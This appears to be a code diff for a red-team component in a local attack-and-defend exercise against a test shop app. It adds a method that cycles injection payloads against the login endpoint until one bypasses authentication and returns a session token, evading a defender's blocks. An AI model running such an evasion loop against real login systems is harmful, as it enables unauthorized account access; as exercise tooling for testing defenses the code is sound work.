@@ -10,6 +10,7 @@ from agent.runner import execute_run
 from agent.state import StateStore
 from agent.verifier import VerifyResult
 from loop.link import Link
+from loop.evade import adapt, login_ladder
 from loop.shop import ACCOUNTS, TEST_PASSWORD
 
 ADDRESS = "127.0.0.66"  # Red's own address on this computer, so Blue can block Red and nobody else
@@ -72,9 +73,28 @@ class Red:
         """API-03. Sends the exported records as they are, so the ids in the file and in GRC are the same."""
         return self.link.send("findings", findings)
 
+    def evade(self, record, sleep=lambda s: None):
+        """The live evasion round: adapt the login bypass until one variant is accepted AND proven.
+        Returns (winning payload or None, VerifyResult). Nothing is believed without the token marker."""
+        def send(payload):
+            return self.client.post(self.shop_url + "/rest/user/login", json={"email": payload, "password": "x"})
+
+        def verify(payload, response):
+            token = (response.json().get("authentication") or {}).get("token")
+            return VerifyResult(bool(token), "boolean_diff",
+                                "the injected login returned a real session token" if token else
+                                "HTTP 200 but no session token: not an authentication bypass",
+                                {"request": f"POST /rest/user/login {{\"email\": {payload!r}}}"})
+
+        step, result = adapt(send, login_ladder(), verify, record=record, sleep=sleep)
+        return (step["payload"] if step else None), result
+
     def try_again(self):
         """The same injection once more. Returns (status, what blocked it)."""
-        answer = self.client.post(self.shop_url + "/rest/user/login", json=INJECTION)
+        return self.try_again_with(INJECTION["email"])
+
+    def try_again_with(self, payload):
+        answer = self.client.post(self.shop_url + "/rest/user/login", json={"email": payload, "password": "x"})
         return answer.status_code, answer.headers.get("X-Blocked-By")
 
     def close(self):
